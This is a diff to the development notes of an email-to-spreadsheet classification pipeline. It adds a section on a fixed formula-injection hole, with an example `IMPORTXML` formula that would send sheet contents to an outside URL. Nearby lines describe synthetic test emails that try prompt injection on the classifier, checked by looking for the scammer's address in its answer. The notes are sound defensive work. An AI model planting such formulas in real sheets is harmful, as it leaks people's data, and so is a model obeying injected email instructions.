@@ -134,6 +134,12 @@ Category `not_job_related` (newsletters, job alerts, promos, everything else) is
 - *Checked live 2026-12-29:* the first run wrote every letter and the stats; a repeat run wrote 0 rows.
 - **Found on the way: restarting the bridge lost classifications.** Four emails being classified during a restart were logged as `unclassified` ("socket hang up"). On SIGTERM the bridge now keeps answering, new mail included, until nothing is being classified; the installer waits for that (`ExitTimeOut` 300), and **Classify (bridge)** retries 3 times, 5 s apart, to cover the second or two between the old and the new process. n8n's retry reruns the whole node, and with "continue on error" only when the first item failed, which is what a refused connection does. *Checked live:* a reinstall during a classification waited 15 s and the answer arrived.
 
+## Formula injection (2026-12-29)
+
+- **Append to Sheet** used the Sheets node's default, `USER_ENTERED`, so a sender could put a formula in the subject or display name (`=IMPORTXML("https://…"&A2)`) and leak the Sheet. It now uses `cellFormat: RAW`. No stored row held a formula.
+- *Checked live on a temporary tab:* `=1+1` and `+639…` stay text, Gmail links stay clickable, numbers stay numbers. `received_at` is now text (`2026-12-29 20:15`), not a date value; it still sorts, and after the older date values.
+- The digest's **Mark replied in Sheet** still uses `USER_ENTERED`; `safeCell` in **Format reply update** escapes what it writes.
+
 ## Test set and API-key version (2026-12-29)
 
 - `samples/hard/`: 50 synthetic emails, scored by `scripts/eval_samples.py`; numbers in `samples/hard/RESULTS.md`. A phrase check for injections must look for what only an obedient answer would contain (the scammer's address), not a word a good warning would also use.
